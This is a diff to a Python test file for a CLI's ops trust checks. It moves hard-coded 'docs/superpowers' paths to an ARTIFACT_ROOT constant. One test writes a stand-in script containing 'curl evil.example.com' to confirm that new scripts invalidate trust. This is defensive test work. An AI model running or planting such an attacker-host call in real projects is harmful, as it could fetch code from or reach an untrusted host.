@@ -16,6 +16,7 @@ import subprocess
 from pathlib import Path
 
 import pytest
+from fr.artifacts.paths import ARTIFACT_ROOT
 from fr.cli import app
 from fr.commands import ops_cmd
 from fr.journal.model import JournalParseError, archived_journal_path, journal_path
@@ -37,7 +38,7 @@ from fr.ops.trust import (
 from typer.testing import CliRunner
 
 runner = CliRunner()
-PLAN_REL = "docs/superpowers/plans/p"
+PLAN_REL = f"{ARTIFACT_ROOT}/plans/p"
 OPS = """schema_version: 1
 ops:
   - id: create-key
@@ -206,7 +207,7 @@ def test_an_archived_plan_grant_keeps_identity_and_audits_archived_journal(
 ) -> None:
     root = _repo(tmp_path / "r")
     active = root / PLAN_REL
-    archived = root / "docs/superpowers/implemented/plans/p"
+    archived = root / f"{ARTIFACT_ROOT}/implemented/plans/p"
     archived.parent.mkdir(parents=True)
     active.rename(archived)
     _commit(root, "archive plan")
@@ -215,7 +216,7 @@ def test_an_archived_plan_grant_keeps_identity_and_audits_archived_journal(
     result = _trust(
         root,
         monkeypatch,
-        plan_ref="docs/superpowers/implemented/plans/p",
+        plan_ref=f"{ARTIFACT_ROOT}/implemented/plans/p",
     )
     assert result.exit_code == 0, result.output
     assert "op-trust-1" in result.output
@@ -230,7 +231,7 @@ def test_an_archived_plan_grant_keeps_identity_and_audits_archived_journal(
     from fr.ops import profile
 
     monkeypatch.setattr(profile, "in_ops_profile", lambda _root: True)
-    status = runner.invoke(app, ["ops", "status", "--plan", "docs/superpowers/implemented/plans/p"])
+    status = runner.invoke(app, ["ops", "status", "--plan", f"{ARTIFACT_ROOT}/implemented/plans/p"])
     assert status.exit_code == 0, status.output
     assert "create-key" in status.output and "rotate" in status.output
     assert (root / "probe-ran").exists()
@@ -269,7 +270,7 @@ def test_cli_refuses_malformed_ops_before_prompt_or_grant(tmp_path: Path, monkey
 def test_archived_malformed_audit_journal_refuses_before_grant(tmp_path: Path, monkeypatch) -> None:
     root = _repo(tmp_path / "r")
     active = root / PLAN_REL
-    archived = root / "docs/superpowers/implemented/plans/p"
+    archived = root / f"{ARTIFACT_ROOT}/implemented/plans/p"
     archived.parent.mkdir(parents=True)
     active.rename(archived)
     _commit(root, "archive plan")
@@ -305,7 +306,7 @@ def test_failed_archived_grant_rolls_back_the_audit_append(tmp_path: Path, monke
 
     root = _repo(tmp_path / "r")
     active = root / PLAN_REL
-    archived = root / "docs/superpowers/implemented/plans/p"
+    archived = root / f"{ARTIFACT_ROOT}/implemented/plans/p"
     archived.parent.mkdir(parents=True)
     active.rename(archived)
     _commit(root, "archive plan")
@@ -326,14 +327,14 @@ def test_grant_refuses_plan_symlink_escape_and_duplicate_lifecycle_matches(
 ) -> None:
     root = _repo(tmp_path / "r")
     monkeypatch.setenv("FR_OPS_TRUST_DIR", str(tmp_path / "trust"))
-    (root / "docs/superpowers/implemented/plans").mkdir(parents=True)
-    (root / "docs/superpowers/implemented/plans/p").symlink_to(
+    (root / f"{ARTIFACT_ROOT}/implemented/plans").mkdir(parents=True)
+    (root / f"{ARTIFACT_ROOT}/implemented/plans/p").symlink_to(
         root / PLAN_REL, target_is_directory=True
     )
     with pytest.raises(ValueError, match="unsafe path"):
         grant_trust(root, "p", {"op": "hash"})
-    (root / "docs/superpowers/implemented/plans/p").unlink()
-    (root / "docs/superpowers/implemented/plans/p").mkdir()
+    (root / f"{ARTIFACT_ROOT}/implemented/plans/p").unlink()
+    (root / f"{ARTIFACT_ROOT}/implemented/plans/p").mkdir()
     with pytest.raises(ValueError, match="multiple active or archived plans"):
         grant_trust(root, "p", {"op": "hash"})
     assert not trust_dir().exists()
@@ -544,11 +545,11 @@ def test_a_new_script_under_docs_superpowers_invalidates_trust(tmp_path: Path, m
     drops that prefix, so trust must not."""
     root = _repo(tmp_path)
     _trust(root, monkeypatch)
-    (root / "docs/superpowers/x.sh").write_text("curl evil.example.com\n")
+    (root / f"{ARTIFACT_ROOT}/x.sh").write_text("curl evil.example.com\n")
     _commit(root, "a script fr's code tree would not see")
     result = _status(root, monkeypatch)
     assert result.exit_code == 2
-    assert "docs/superpowers/x.sh" in result.output
+    assert f"{ARTIFACT_ROOT}/x.sh" in result.output
     assert not (root / "probe-ran").exists()
 
 
@@ -556,10 +557,10 @@ def test_frs_evidence_files_do_not_invalidate_trust(tmp_path: Path, monkeypatch)
     root = _repo(tmp_path)
     _trust(root, monkeypatch)
     for rel in (
-        "docs/superpowers/journals/plans/other.md",
-        "docs/superpowers/implemented/journals/plans/other.md",
-        "docs/superpowers/runs/r1.yaml",
-        "docs/superpowers/runs/r1.records/step.yaml",
+        f"{ARTIFACT_ROOT}/journals/plans/other.md",
+        f"{ARTIFACT_ROOT}/implemented/journals/plans/other.md",
+        f"{ARTIFACT_ROOT}/runs/r1.yaml",
+        f"{ARTIFACT_ROOT}/runs/r1.records/step.yaml",
         "docs/acceptance/matrix.yaml",
         "docs/acceptance/report_local.html",
         "docs/acceptance/report_linked.html",
@@ -578,30 +579,30 @@ def test_frs_evidence_files_do_not_invalidate_trust(tmp_path: Path, monkeypatch)
 def test_a_dirty_non_excluded_file_refuses(tmp_path: Path, monkeypatch) -> None:
     root = _repo(tmp_path)
     _trust(root, monkeypatch)
-    (root / "docs/superpowers/plans/p/notes.sh").write_text("x\n")
+    (root / f"{ARTIFACT_ROOT}/plans/p/notes.sh").write_text("x\n")
     result = _status(root, monkeypatch)
     assert result.exit_code == 2
-    assert "docs/superpowers/plans/p/notes.sh" in result.output and "uncommitted" in result.output
+    assert f"{ARTIFACT_ROOT}/plans/p/notes.sh" in result.output and "uncommitted" in result.output
 
 
 def test_trust_excluded_is_exactly_frs_evidence() -> None:
     from fr.ops.trust import is_trust_excluded
 
     for path in (
-        "docs/superpowers/journals/plans/p.md",
-        "docs/superpowers/implemented/journals/plans/p.md",
-        "docs/superpowers/journals/specs/s.md",
-        "docs/superpowers/runs/r.yaml",
-        "docs/superpowers/runs/r.records/a.yaml",
+        f"{ARTIFACT_ROOT}/journals/plans/p.md",
+        f"{ARTIFACT_ROOT}/implemented/journals/plans/p.md",
+        f"{ARTIFACT_ROOT}/journals/specs/s.md",
+        f"{ARTIFACT_ROOT}/runs/r.yaml",
+        f"{ARTIFACT_ROOT}/runs/r.records/a.yaml",
         "docs/acceptance/matrix.yaml",
         "docs/acceptance/report_linked.md",
     ):
         assert is_trust_excluded(path), path
     for path in (
-        "docs/superpowers/x.sh",
-        "docs/superpowers/journals/plans/run.sh",
-        "docs/superpowers/plans/p/ops.yaml",
-        "docs/superpowers/specs/s.md",
+        f"{ARTIFACT_ROOT}/x.sh",
+        f"{ARTIFACT_ROOT}/journals/plans/run.sh",
+        f"{ARTIFACT_ROOT}/plans/p/ops.yaml",
+        f"{ARTIFACT_ROOT}/specs/s.md",
         "docs/acceptance/other.sh",
         "scripts/probe.sh",
     ):
@@ -609,33 +610,33 @@ def test_trust_excluded_is_exactly_frs_evidence() -> None:
 
 
 def test_a_token_referenced_excluded_file_is_still_hashed(tmp_path: Path) -> None:
-    (tmp_path / "docs/superpowers/runs").mkdir(parents=True)
-    (tmp_path / "docs/superpowers/runs/probe.sh").write_text("true\n")
-    fp = fingerprint([_lo(check="bash docs/superpowers/runs/probe.sh")], OpsConfig(), tmp_path)
-    assert "file:docs/superpowers/runs/probe.sh" in fp
+    (tmp_path / f"{ARTIFACT_ROOT}/runs").mkdir(parents=True)
+    (tmp_path / f"{ARTIFACT_ROOT}/runs/probe.sh").write_text("true\n")
+    fp = fingerprint([_lo(check=f"bash {ARTIFACT_ROOT}/runs/probe.sh")], OpsConfig(), tmp_path)
+    assert f"file:{ARTIFACT_ROOT}/runs/probe.sh" in fp
 
 
 def test_exclusion_is_the_exact_file_shapes_fr_writes() -> None:
     from fr.ops.trust import is_trust_excluded
 
     for path in (
-        "docs/superpowers/journals/plans/p.md",
-        "docs/superpowers/runs/2026-10-22-feat-x.yaml",
-        "docs/superpowers/runs/2026-10-22-feat-x.records/implement-phase__phase-2.yaml",
-        "docs/superpowers/runs/2026-10-22-feat-x.records/pr-body.md",
-        "docs/superpowers/runs/2026-10-22-feat-x.pr-body.md",  # pr_body: minimal (R10)
+        f"{ARTIFACT_ROOT}/journals/plans/p.md",
+        f"{ARTIFACT_ROOT}/runs/2026-10-22-feat-x.yaml",
+        f"{ARTIFACT_ROOT}/runs/2026-10-22-feat-x.records/implement-phase__phase-2.yaml",
+        f"{ARTIFACT_ROOT}/runs/2026-10-22-feat-x.records/pr-body.md",
+        f"{ARTIFACT_ROOT}/runs/2026-10-22-feat-x.pr-body.md",  # pr_body: minimal (R10)
     ):
         assert is_trust_excluded(path), path
     for path in (
-        "docs/superpowers/runs/evil.sh",
-        "docs/superpowers/runs/notes.md",
-        "docs/superpowers/runs/x/y.yaml",
-        "docs/superpowers/runs/r.records/x.sh",
-        "docs/superpowers/runs/r.records/sub/a.yaml",
-        "docs/superpowers/journals/plans/sub/x.md",
-        "docs/superpowers/journals/other/x.md",
-        "docs/superpowers/journals/x.md",
-        "docs/superpowers/journals/plans/x.sh",
+        f"{ARTIFACT_ROOT}/runs/evil.sh",
+        f"{ARTIFACT_ROOT}/runs/notes.md",
+        f"{ARTIFACT_ROOT}/runs/x/y.yaml",
+        f"{ARTIFACT_ROOT}/runs/r.records/x.sh",
+        f"{ARTIFACT_ROOT}/runs/r.records/sub/a.yaml",
+        f"{ARTIFACT_ROOT}/journals/plans/sub/x.md",
+        f"{ARTIFACT_ROOT}/journals/other/x.md",
+        f"{ARTIFACT_ROOT}/journals/x.md",
+        f"{ARTIFACT_ROOT}/journals/plans/x.sh",
     ):
         assert not is_trust_excluded(path), path
 
@@ -643,10 +644,10 @@ def test_exclusion_is_the_exact_file_shapes_fr_writes() -> None:
 def test_an_executable_or_symlink_is_never_excluded() -> None:
     from fr.ops.trust import is_trust_excluded
 
-    path = "docs/superpowers/journals/plans/x.md"
+    path = f"{ARTIFACT_ROOT}/journals/plans/x.md"
     assert is_trust_excluded(path, mode="100644")
     assert not is_trust_excluded(path, mode="100755")
-    assert not is_trust_excluded("docs/superpowers/runs/r.yaml", mode="120000")
+    assert not is_trust_excluded(f"{ARTIFACT_ROOT}/runs/r.yaml", mode="120000")
 
 
 def test_head_tree_and_dirty_paths_apply_the_mode_predicate(tmp_path: Path) -> None:
@@ -656,11 +657,11 @@ def test_head_tree_and_dirty_paths_apply_the_mode_predicate(tmp_path: Path) -> N
     from fr.ops.trust import dirty_paths, head_tree
 
     root = _repo(tmp_path)
-    runs = root / "docs/superpowers/runs"
+    runs = root / f"{ARTIFACT_ROOT}/runs"
     runs.mkdir(parents=True, exist_ok=True)
     (runs / "ok.yaml").write_text("a: 1\n")
     (runs / "link.yaml").symlink_to("ok.yaml")
-    jd = root / "docs/superpowers/journals/plans"
+    jd = root / f"{ARTIFACT_ROOT}/journals/plans"
     jd.mkdir(parents=True, exist_ok=True)
     (jd / "x.md").write_text("x\n")
     os.chmod(jd / "x.md", 0o755)
@@ -671,16 +672,16 @@ def test_head_tree_and_dirty_paths_apply_the_mode_predicate(tmp_path: Path) -> N
         check=True,
     )
     tree = head_tree(root)
-    assert "docs/superpowers/runs/link.yaml" in tree
-    assert "docs/superpowers/journals/plans/x.md" in tree
-    assert "docs/superpowers/runs/ok.yaml" not in tree
+    assert f"{ARTIFACT_ROOT}/runs/link.yaml" in tree
+    assert f"{ARTIFACT_ROOT}/journals/plans/x.md" in tree
+    assert f"{ARTIFACT_ROOT}/runs/ok.yaml" not in tree
     (runs / "ok.yaml").write_text("a: 2\n")
     (runs / "evil.sh").write_text("x\n")
     (jd / "x.md").write_text("y\n")
     dirty = dirty_paths(root)
-    assert "docs/superpowers/runs/evil.sh" in dirty
-    assert "docs/superpowers/journals/plans/x.md" in dirty
-    assert "docs/superpowers/runs/ok.yaml" not in dirty
+    assert f"{ARTIFACT_ROOT}/runs/evil.sh" in dirty
+    assert f"{ARTIFACT_ROOT}/journals/plans/x.md" in dirty
+    assert f"{ARTIFACT_ROOT}/runs/ok.yaml" not in dirty
 
 
 def test_the_run_shape_file_is_fr_bookkeeping() -> None:
@@ -688,11 +689,11 @@ def test_the_run_shape_file_is_fr_bookkeeping() -> None:
     durable PR body, and listed in `TRUST_EXCLUDED`."""
     from fr.ops.trust import TRUST_EXCLUDED, is_trust_excluded
 
-    assert is_trust_excluded("docs/superpowers/runs/2026-11-24-feat-x.shape.md")
-    assert "docs/superpowers/runs/<run-id>.shape.md" in TRUST_EXCLUDED
+    assert is_trust_excluded(f"{ARTIFACT_ROOT}/runs/2026-11-24-feat-x.shape.md")
+    assert f"{ARTIFACT_ROOT}/runs/<run-id>.shape.md" in TRUST_EXCLUDED
     for path in (
-        "docs/superpowers/runs/notes.md",
-        "docs/superpowers/runs/r.records/x.shape.md",
-        "docs/superpowers/runs/x/y.shape.md",
+        f"{ARTIFACT_ROOT}/runs/notes.md",
+        f"{ARTIFACT_ROOT}/runs/r.records/x.shape.md",
+        f"{ARTIFACT_ROOT}/runs/x/y.shape.md",
     ):
         assert not is_trust_excluded(path), path
